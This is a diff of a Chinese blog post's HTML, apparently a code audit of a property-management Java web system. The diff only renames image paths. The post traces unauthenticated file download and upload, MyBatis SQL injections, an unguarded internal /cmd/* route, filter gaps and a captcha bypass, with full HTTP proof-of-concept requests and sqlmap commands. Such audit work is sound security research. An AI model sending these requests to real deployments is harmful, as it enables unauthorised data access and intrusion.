-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-9.png" alt="callCenterService转发请求"></p>
+<p><img src="/images/audit-9.png" alt="callCenterService转发请求"></p>
 <p>继续跟进 <code>com.target.api.smo.impl.ApiServiceSMOImpl#service</code>，后进入 <code>invokeBusinessSystem(dataFlow)</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">//todo 6.0 调用下游系统</span></span><br><span class="line">invokeBusinessSystem(dataFlow);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-10.png" alt="ApiServiceSMOImpl处理CMD类型"></p>
+<p><img src="/images/audit-10.png" alt="ApiServiceSMOImpl处理CMD类型"></p>
 <p>跟进 <code>dealCmd</code> 方法：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">dealCmd(appService, dataFlow, dataFlow.getReqJson());</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-11.png" alt="跟进dealCmd方法"></p>
+<p><img src="/images/audit-11.png" alt="跟进dealCmd方法"></p>
 <p>在此处拼接出内部地址 <code>/cmd/file.getFile</code>，并通过 <code>RestTemplate</code> 向本机端口发起内部 <code>POST</code> 请求：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-12.png" alt="RestTemplate发起内部请求"></p>
+<p><img src="/images/audit-12.png" alt="RestTemplate发起内部请求"></p>
 <p>跟踪至 <code>/cmd/</code> 入口 <code>com.target.service.api.CmdApi#service</code>，将请求头与参数装入 <code>headers</code> 并调用 <code>cmdServiceSMOImpl.cmd(postInfo, headers)</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">cmdServiceSMOImpl.cmd(postInfo, headers);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-13.png" alt="CmdApi分发请求"></p>
+<p><img src="/images/audit-13.png" alt="CmdApi分发请求"></p>
 <p>顺着 <code>CmdServiceSMOImpl.cmd()</code> -&gt; <code>ServiceCmdEventPublishing#multicastEvent</code> -&gt; <code>invokeListener</code> 往下追踪，最终会依次触发目标指令类的校验与执行方法：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">listener.validate(event, dataFlowContext, reqJson); <span class="comment">// 先执行参数校验</span></span><br><span class="line">listener.doCmd(event, dataFlowContext, reqJson);    <span class="comment">// 校验通过后执行业务逻辑</span></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-14.png" alt="ServiceCmdEventPublishing触发监听器"></p>
+<p><img src="/images/audit-14.png" alt="ServiceCmdEventPublishing触发监听器"></p>
 <p>全局搜索 <code>&quot;file.getFile&quot;</code> 定位到 <code>com.target.common.cmd.file.GetFileCmd</code>，在其 <code>doCmd</code> 方法中发现直接使用前端传入的 <code>fileId</code> 查询文件，全程未做路径穿越过滤与归属权限校验：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">fileDto.setFileSaveName(reqJson.getString(<span class="string">&quot;fileId&quot;</span>));</span><br><span class="line">List&lt;FileDto&gt; fileDtos = fileInnerServiceSMOImpl.queryFiles(fileDto);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-15.png" alt="GetFileCmd查询文件"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-16.png" alt="FileInnerServiceSMOImpl跟进"></p>
+<p><img src="/images/audit-15.png" alt="GetFileCmd查询文件"></p>
+<p><img src="/images/audit-16.png" alt="FileInnerServiceSMOImpl跟进"></p>
 <p>回到下载响应处理处，只要传入任意非空的 <code>communityId</code> 并指定 <code>fileId</code>，即可未授权读取服务器上的目标文件：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-17.png" alt="文件流输出逻辑"></p>
+<p><img src="/images/audit-17.png" alt="文件流输出逻辑"></p>
 <p><strong>漏洞复现 PoC：</strong></p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/callComponent/download/getFile/file?fileId=要读取的文件名&amp;communityId=asdas</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>127.0.0.1:8008</span><br><span class="line"><span class="attribute">sec-ch-ua-platform</span><span class="punctuation">: </span>&quot;macOS&quot;</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>multipart/form-data; boundary=----WebKitFormBoundaryQK4nJiQAawpaHBVM</span><br><span class="line"><span class="attribute">Content-Length</span><span class="punctuation">: </span>0</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-18.png" alt="未授权文件下载验证结果"></p>
+<p><img src="/images/audit-18.png" alt="未授权文件下载验证结果"></p>
 <hr>
 <h3 id="2-2-未授权任意文件上传"><a href="#2-2-未授权任意文件上传" class="headerlink" title="2.2 未授权任意文件上传"></a>2.2 未授权任意文件上传</h3><p>与文件下载逻辑一致，上传路径 <code>/callComponent/upload/uploadVedio/upload</code> 同样在未登录时跳过 <code>hasPrivilege</code> 校验，并通过反射调用 Spring 容器中名为 <code>uploadVedio</code> 的组件：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-19.png" alt="uploadVedio组件入口"></p>
+<p><img src="/images/audit-19.png" alt="uploadVedio组件入口"></p>
 <p>跟进 <code>com.target.api.smo.file.impl.UploadVedioSMOImpl#upload</code>，发现代码未对上传文件的后缀名、MIME 类型或文件内容做任何安全校验：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-20.png" alt="UploadVedioSMOImpl上传逻辑1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-21.png" alt="UploadVedioSMOImpl上传逻辑2"></p>
+<p><img src="/images/audit-20.png" alt="UploadVedioSMOImpl上传逻辑1"></p>
+<p><img src="/images/audit-21.png" alt="UploadVedioSMOImpl上传逻辑2"></p>
 <p><strong>漏洞复现 PoC：</strong></p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/callComponent/upload/uploadVedio/upload</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>127.0.0.1:8008</span><br><span class="line"><span class="attribute">sec-ch-ua-platform</span><span class="punctuation">: </span>&quot;macOS&quot;</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>multipart/form-data; boundary=----WebKitFormBoundaryQK4nJiQAawpaHBVM</span><br><span class="line"><span class="attribute">Content-Length</span><span class="punctuation">: </span>164</span><br><span class="line"></span><br><span class="line"><span class="language-pgsql"><span class="comment">------WebKitFormBoundaryQK4nJiQAawpaHBVM</span></span></span><br><span class="line"><span class="language-pgsql">Content-Disposition: form-data; <span class="type">name</span>=&quot;uploadFile&quot;;filename=&quot;test.txt&quot;</span></span><br><span class="line"><span class="language-pgsql"></span></span><br><span class="line"><span class="language-pgsql"><span class="number">123</span></span></span><br><span class="line"><span class="language-pgsql"><span class="comment">------WebKitFormBoundaryQK4nJiQAawpaHBVM--</span></span></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-22.png" alt="未授权文件上传验证结果"></p>
+<p><img src="/images/audit-22.png" alt="未授权文件上传验证结果"></p>
 <hr>
 <h2 id="三、-SQL-注入漏洞审计"><a href="#三、-SQL-注入漏洞审计" class="headerlink" title="三、 SQL 注入漏洞审计"></a>三、 SQL 注入漏洞审计</h2><h3 id="3-1-优惠类型查询-SQL-注入（需登录）"><a href="#3-1-优惠类型查询-SQL-注入（需登录）" class="headerlink" title="3.1 优惠类型查询 SQL 注入（需登录）"></a>3.1 优惠类型查询 SQL 注入（需登录）</h3><p>在项目 MyBatis 映射文件中全局搜索 <code>${</code> 危险拼接符，发现大量直接拼接参数的 SQL 语句：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-23.png" alt="全局搜索\${拼接点"></p>
+<p><img src="/images/audit-23.png" alt="全局搜索\${拼接点"></p>
 <p>定位到 <code>mapper/fee/ApplyRoomDiscountTypeServiceDaoImplMapper.xml:61</code>，发现 <code>typeName</code> 使用 <code>${}</code> 进行拼接：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-24.png" alt="ApplyRoomDiscountTypeMapper注入点"></p>
+<p><img src="/images/audit-24.png" alt="ApplyRoomDiscountTypeMapper注入点"></p>
 <p>沿着调用链向上回溯：</p>
 <ol>
 <li>DAO 层：<code>com.target.fee.dao.impl.ApplyRoomDiscountTypeServiceDaoImpl#queryApplyRoomDiscountTypesCount</code></li>
 </ol>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-25.png" alt="DAO层调用"></p>
+<p><img src="/images/audit-25.png" alt="DAO层调用"></p>
 <ol>
 <li>SMO 层：<code>com.target.fee.smo.impl.ApplyRoomDiscountTypeInnerServiceSMOImpl#queryApplyRoomDiscountTypesCount</code></li>
 </ol>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-26.png" alt="SMO层调用"></p>
+<p><img src="/images/audit-26.png" alt="SMO层调用"></p>
 <ol>
 <li>BMO 层：<code>com.target.fee.bmo.applyRoomDiscountType.impl.GetApplyRoomDiscountTypeBMOImpl#get</code></li>
 </ol>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-27.png" alt="BMO层调用"></p>
+<p><img src="/images/audit-27.png" alt="BMO层调用"></p>
 <ol>
 <li>Controller 入口：<code>com.target.fee.api.ApplyRoomDiscountApi#queryApplyRoomDiscountType</code>，对应路由为 <code>/app/applyRoomDiscount/queryApplyRoomDiscountType</code>：</li>
 </ol>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-28.png" alt="Controller入口"></p>
+<p><img src="/images/audit-28.png" alt="Controller入口"></p>
 <p><strong>漏洞复现 PoC：</strong></p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/app/applyRoomDiscount/queryApplyRoomDiscountType?communityId=1&amp;page=1&amp;row=10&amp;typeName=*</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>127.0.0.1:8008</span><br><span class="line"><span class="attribute">sec-ch-ua-platform</span><span class="punctuation">: </span>&quot;macOS&quot;</span><br><span class="line"><span class="attribute">Authorization</span><span class="punctuation">: </span>Bearer &lt;VALID_TOKEN&gt;</span><br><span class="line"><span class="attribute">SIGN</span><span class="punctuation">: </span></span><br><span class="line"><span class="attribute">Accept-Language</span><span class="punctuation">: </span>zh-CN,zh;q=0.9</span><br><span class="line"><span class="attribute">sec-ch-ua</span><span class="punctuation">: </span>&quot;Chromium&quot;;v=&quot;149&quot;, &quot;Not)A;Brand&quot;;v=&quot;24&quot;</span><br><span class="line"><span class="attribute">TRANSACTION-ID</span><span class="punctuation">: </span>99840f3f-dcfd-4bd5-8b29-e15af0f830ee</span><br><span class="line"><span class="attribute">sec-ch-ua-mobile</span><span class="punctuation">: </span>?0</span><br><span class="line"><span class="attribute">REQ-TIME</span><span class="punctuation">: </span>20261124174308</span><br><span class="line"><span class="attribute">user-id</span><span class="punctuation">: </span>-1</span><br><span class="line"><span class="attribute">Accept</span><span class="punctuation">: </span>application/json</span><br><span class="line"><span class="attribute">X-Requested-With</span><span class="punctuation">: </span>XMLHttpRequest</span><br><span class="line"><span class="attribute">User-Agent</span><span class="punctuation">: </span>Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/149.0.0.0 Safari/537.36</span><br><span class="line"><span class="attribute">app-id</span><span class="punctuation">: </span>8000418004</span><br><span class="line"><span class="attribute">Sec-Fetch-Site</span><span class="punctuation">: </span>same-origin</span><br><span class="line"><span class="attribute">Sec-Fetch-Mode</span><span class="punctuation">: </span>cors</span><br><span class="line"><span class="attribute">Sec-Fetch-Dest</span><span class="punctuation">: </span>empty</span><br><span class="line"><span class="attribute">Referer</span><span class="punctuation">: </span>http://127.0.0.1:3000/</span><br><span class="line"><span class="attribute">Accept-Encoding</span><span class="punctuation">: </span>gzip, deflate, br</span><br><span class="line"><span class="attribute">Connection</span><span class="punctuation">: </span>keep-alive</span><br></pre></td></tr></table></figure>
 
 <p>使用 <code>sqlmap -r /Users/n0ne/Desktop/1.txt --batch --level=2</code> 成功注入：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-29.png" alt="sqlmap验证结果1"></p>
+<p><img src="/images/audit-29.png" alt="sqlmap验证结果1"></p>
 <hr>
 <h3 id="3-2-设备台账查询未授权-SQL-注入"><a href="#3-2-设备台账查询未授权-SQL-注入" class="headerlink" title="3.2 设备台账查询未授权 SQL 注入"></a>3.2 设备台账查询未授权 SQL 注入</h3><p>查看 <code>ServiceConfiguration.java</code> 的免登录白名单配置，发现 <code>equipmentAccount.listEquipmentAccount</code> 接口允许匿名访问：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-30.png" alt="ServiceConfiguration白名单"></p>
+<p><img src="/images/audit-30.png" alt="ServiceConfiguration白名单"></p>
 <p>跟进对应的指令类 <code>com.target.common.cmd.equipmentAccount.ListEquipmentAccountCmd</code>，其在 <code>doCmd</code> 中调用了 <code>queryEquipmentAccountsCount</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">int</span> <span class="variable">count</span> <span class="operator">=</span> equipmentAccountV1InnerServiceSMOImpl.queryEquipmentAccountsCount(equipmentAccountDto);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-31.png" alt="ListEquipmentAccountCmd调用查询"></p>
+<p><img src="/images/audit-31.png" alt="ListEquipmentAccountCmd调用查询"></p>
 <p>查看底层 XML 映射文件，发现 <code>machineName</code> 条件直接使用了 <code>%${machineName}%</code> 进行模糊拼接，构成未授权 SQL 注入：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-32.png" alt="machineName注入点"></p>
+<p><img src="/images/audit-32.png" alt="machineName注入点"></p>
 <p><strong>漏洞复现 PoC：</strong></p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">GET</span> <span class="string">/app/equipmentAccount.listEquipmentAccount?communityId=701026102800000000000001&amp;page=1&amp;row=10&amp;machineName=x</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>localhost:8008</span><br><span class="line"><span class="attribute">app-id</span><span class="punctuation">: </span>8000418004</span><br><span class="line"><span class="attribute">TRANSACTION-ID</span><span class="punctuation">: </span>11111111-2222-3333-4444-555555555556</span><br><span class="line"><span class="attribute">REQ-TIME</span><span class="punctuation">: </span>20261124091030</span><br><span class="line"><span class="attribute">SIGN</span>:</span><br><span class="line"><span class="attribute">user-id</span><span class="punctuation">: </span>-1</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/json</span><br></pre></td></tr></table></figure>
 
 <p>使用 <code>sqlmap -r sqlmap-request.txt --batch --level=3</code> 成功跑出注入：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-33.png" alt="sqlmap验证结果2"></p>
+<p><img src="/images/audit-33.png" alt="sqlmap验证结果2"></p>
 <hr>
 <h2 id="四、-鉴权与路由绕过漏洞审计"><a href="#四、-鉴权与路由绕过漏洞审计" class="headerlink" title="四、 鉴权与路由绕过漏洞审计"></a>四、 鉴权与路由绕过漏洞审计</h2><h3 id="4-1-内部-cmd-路由未授权调用（可组合-SQL-注入）"><a href="#4-1-内部-cmd-路由未授权调用（可组合-SQL-注入）" class="headerlink" title="4.1 内部 /cmd/* 路由未授权调用（可组合 SQL 注入）"></a>4.1 内部 <code>/cmd/*</code> 路由未授权调用（可组合 SQL 注入）</h3><p>回顾过滤器配置，系统仅对 <code>/app/*</code>、<code>/callComponent/*</code>、<code>/flow/*</code> 等路径开启了拦截，<strong>遗漏了内部指令分发路径 <code>/cmd/*</code></strong>：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-34.png" alt="过滤器遗漏&#x2F;cmd路径"></p>
+<p><img src="/images/audit-34.png" alt="过滤器遗漏&#x2F;cmd路径"></p>
 <p>正常业务请求通过 <code>com/目标系统/api/controller/app/AppController.java</code> 进入网关：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 进入接口相关业务处理</span></span><br><span class="line">responseEntity = apiSMOImpl.doApi(postInfo, headers, request);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-35.png" alt="AppController入口"></p>
+<p><img src="/images/audit-35.png" alt="AppController入口"></p>
 <p>在 <code>com.target.api.smo.api.impl.ApiSMOImpl#doApi</code> 中完成应用级与 <code>p_privilege</code> 权限表校验后，调用 <code>apiServiceSMOImpl.service(body, headers)</code>：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 应用是否有接口权限校验</span></span><br><span class="line">ResponseEntity&lt;String&gt; responseEntity = apiServiceSMOImpl.service(body, headers);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-36.png" alt="ApiSMOImpl权限校验"></p>
+<p><img src="/images/audit-36.png" alt="ApiSMOImpl权限校验"></p>
 <p>进入 <code>ApiServiceSMOImpl#service</code> -&gt; <code>invokeBusinessSystem(dataFlow)</code> -&gt; <code>dealCmd(appService, dataFlow, dataFlow.getReqJson())</code>：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-37.png" alt="ApiServiceSMOImpl转发1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-38.png" alt="ApiServiceSMOImpl转发2"></p>
+<p><img src="/images/audit-37.png" alt="ApiServiceSMOImpl转发1"></p>
+<p><img src="/images/audit-38.png" alt="ApiServiceSMOImpl转发2"></p>
 <p>网关最终通过 <code>RestTemplate</code> 向本机 <code>/cmd/{serviceCode}</code> 发起内部 <code>POST</code> 请求，而 <code>CmdApi</code> 自身未调用 <code>privilegeSMOImpl.hasPrivilege</code> 进行二次鉴权：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-39.png" alt="内部调用&#x2F;cmd&#x2F;接口"></p>
+<p><img src="/images/audit-39.png" alt="内部调用&#x2F;cmd&#x2F;接口"></p>
 <blockquote>
 <p><strong>利用思路：</strong> 由于 <code>/cmd/*</code> 既不在过滤器拦截范围内，接口内部也不做登录与权限校验，攻击者可直接请求 <code>POST /cmd/&lt;serviceCode&gt;</code> 未授权调用所有 <code>@目标系统Cmd</code> 接口。</p>
 </blockquote>
 <p>以 <code>com.target.oa.cmd.workType.ListWorkTypeCmd</code>（<code>serviceCode = &quot;workType.listWorkType&quot;</code>）为例，其查询方法存在 <code>%${typeName}%</code> SQL 注入点：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">@目标系统Cmd(serviceCode = <span class="string">&quot;workType.listWorkType&quot;</span>)</span><br><span class="line"><span class="type">int</span> <span class="variable">count</span> <span class="operator">=</span> workTypeV1InnerServiceSMOImpl.queryWorkTypesCount(workTypeDto);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-40.png" alt="ListWorkTypeCmd代码"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-41.png" alt="typeName SQL注入点"></p>
+<p><img src="/images/audit-40.png" alt="ListWorkTypeCmd代码"></p>
+<p><img src="/images/audit-41.png" alt="typeName SQL注入点"></p>
 <p><strong>漏洞复现 PoC（未授权访问 + SQL 注入）：</strong></p>
 <figure class="highlight http"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/cmd/workType.listWorkType</span> <span class="meta">HTTP/1.1</span></span><br><span class="line"><span class="attribute">Host</span><span class="punctuation">: </span>127.0.0.1:8008</span><br><span class="line"><span class="attribute">Content-Length</span><span class="punctuation">: </span>60</span><br><span class="line"><span class="attribute">Content-Type</span><span class="punctuation">: </span>application/json</span><br><span class="line"><span class="attribute">store-type-cd</span><span class="punctuation">: </span>800900000003</span><br><span class="line"></span><br><span class="line"><span class="language-css">&#123;&quot;<span class="attribute">page</span>&quot;: <span class="number">1</span>, <span class="string">&quot;row&quot;</span>:<span class="number">99</span>,</span></span><br><span class="line"><span class="language-css"><span class="string">&quot;typeName&quot;</span>:<span class="string">&quot;1*&quot;</span>,</span></span><br><span class="line"><span class="language-css"><span class="string">&quot;communityId&quot;</span>:<span class="number">1</span></span></span><br><span class="line"><span class="language-css">&#125;</span></span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-42.png" alt="&#x2F;cmd未授权SQL注入验证"></p>
+<p><img src="/images/audit-42.png" alt="&#x2F;cmd未授权SQL注入验证"></p>
 <hr>
 <h3 id="4-2-非-app-前缀控制器未授权访问"><a href="#4-2-非-app-前缀控制器未授权访问" class="headerlink" title="4.2 非 /app 前缀控制器未授权访问"></a>4.2 非 <code>/app</code> 前缀控制器未授权访问</h3><p>再次核对 <code>com.target.api.configuration.ServiceConfiguration</code> 中的 <code>JwtFilter</code> 注册配置，由于未配置 <code>/*</code> 兜底拦截，所有不以 <code>/app</code>、<code>/flow</code>、<code>/callComponent</code> 开头的 <code>@RestController</code> 接口均可绕过登录拦截器直接访问：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">registrationBean.setFilter(<span class="keyword">new</span> <span class="title class_">JwtFilter</span>());</span><br><span class="line">registrationBean.addUrlPatterns(<span class="string">&quot;/&quot;</span>);</span><br><span class="line">registrationBean.addUrlPatterns(<span class="string">&quot;/callComponent/*&quot;</span>);</span><br><span class="line">registrationBean.addUrlPatterns(<span class="string">&quot;/flow/*&quot;</span>);</span><br><span class="line">registrationBean.addUrlPatterns(<span class="string">&quot;/app/*&quot;</span>);</span><br><span class="line">registrationBean.addInitParameter(<span class="string">&quot;excludedUri&quot;</span>, exclusions.toString());</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-43.png" alt="JwtFilter配置范围"></p>
+<p><img src="/images/audit-43.png" alt="JwtFilter配置范围"></p>
 <p>全局搜索 <code>@RestController</code> 筛选非 <code>/app</code> 路由的控制器：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-44.png" alt="搜索@RestController"></p>
+<p><img src="/images/audit-44.png" alt="搜索@RestController"></p>
 <p>直接未授权请求物业员工查询接口 <code>http://127.0.0.1:8008/storeStaff/getPropertyStaffs?page=1&amp;row=3</code>，成功返回敏感员工信息：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-45.png" alt="未授权获取物业员工信息"></p>
+<p><img src="/images/audit-45.png" alt="未授权获取物业员工信息"></p>
 <hr>
 <h2 id="五、-认证与会话安全分析"><a href="#五、-认证与会话安全分析" class="headerlink" title="五、 认证与会话安全分析"></a>五、 认证与会话安全分析</h2><h3 id="5-1-登录图形验证码绕过"><a href="#5-1-登录图形验证码绕过" class="headerlink" title="5.1 登录图形验证码绕过"></a>5.1 登录图形验证码绕过</h3><p>在过滤器白名单中查看登录相关放行接口：</p>
 <figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">exclusions.append(<span class="string">&quot;/app/login.pcUserLogin,&quot;</span>);</span><br><span class="line">exclusions.append(<span class="string">&quot;/app/login.accessTokenLogin,&quot;</span>);</span><br><span class="line">exclusions.append(<span class="string">&quot;/app/login.getAccessToken,&quot;</span>);</span><br><span class="line">exclusions.append(<span class="string">&quot;/app/user.ownerUserLoginByOpenId,&quot;</span>);</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-46.png" alt="登录接口白名单"></p>
+<p><img src="/images/audit-46.png" alt="登录接口白名单"></p>
 <p>跟进 <code>com.target.user.cmd.login.PcUserLoginCmd#validate</code> 方法，发现代码仅在请求头的 <code>app-id</code> 等于系统配置的 <code>web_app_id</code> 时才校验图形验证码——<strong>只要将 <code>app-id</code> 替换为其他合法应用 ID，即可直接跳过验证码校验</strong>：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-47.png" alt="PcUserLoginCmd验证码校验逻辑1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-48.png" alt="PcUserLoginCmd验证码校验逻辑2"></p>
+<p><img src="/images/audit-47.png" alt="PcUserLoginCmd验证码校验逻辑1"></p>
+<p><img src="/images/audit-48.png" alt="PcUserLoginCmd验证码校验逻辑2"></p>
 <p>直接发送精简登录包时，网关会拦截并提示缺少必填请求头：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-49.png" alt="缺少请求头报错"></p>
+<p><img src="/images/audit-49.png" alt="缺少请求头报错"></p>
 <p>查看 <code>/app/*</code> 网关必经的 <code>ApiServiceSMOImpl</code> 校验逻辑，发现请求头必须包含 <code>app-id</code>、<code>TRANSACTION-ID</code>、<code>REQ-TIME</code>、<code>user-id</code>：</p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-50.png" alt="ApiServiceSMOImpl请求头校验1"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-51.png" alt="ApiServiceSMOImpl请求头校验2"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-52.png" alt="ApiServiceSMOImpl请求头校验3"></p>
-<p><img src="/images/%E7%9B%AE%E6%A0%87%E7%B3%BB%E7%BB%9F-master-53.png" alt="ApiServiceSMOImpl请求头校验4"></p>
+<p><img src="/images/audit-50.png" alt="ApiServiceSMOImpl请求头校验1"></p>
+<p><img src="/images/audit-51.png" alt="ApiServiceSMOImpl请求头校验2"></p>
+<p><img src="/images/audit-52.png" alt="ApiServiceSMOImpl请求头校验3"></p>
+<p><img src="/images/audit-53.png" alt="ApiServiceSMOImpl请求头校验4"></p>
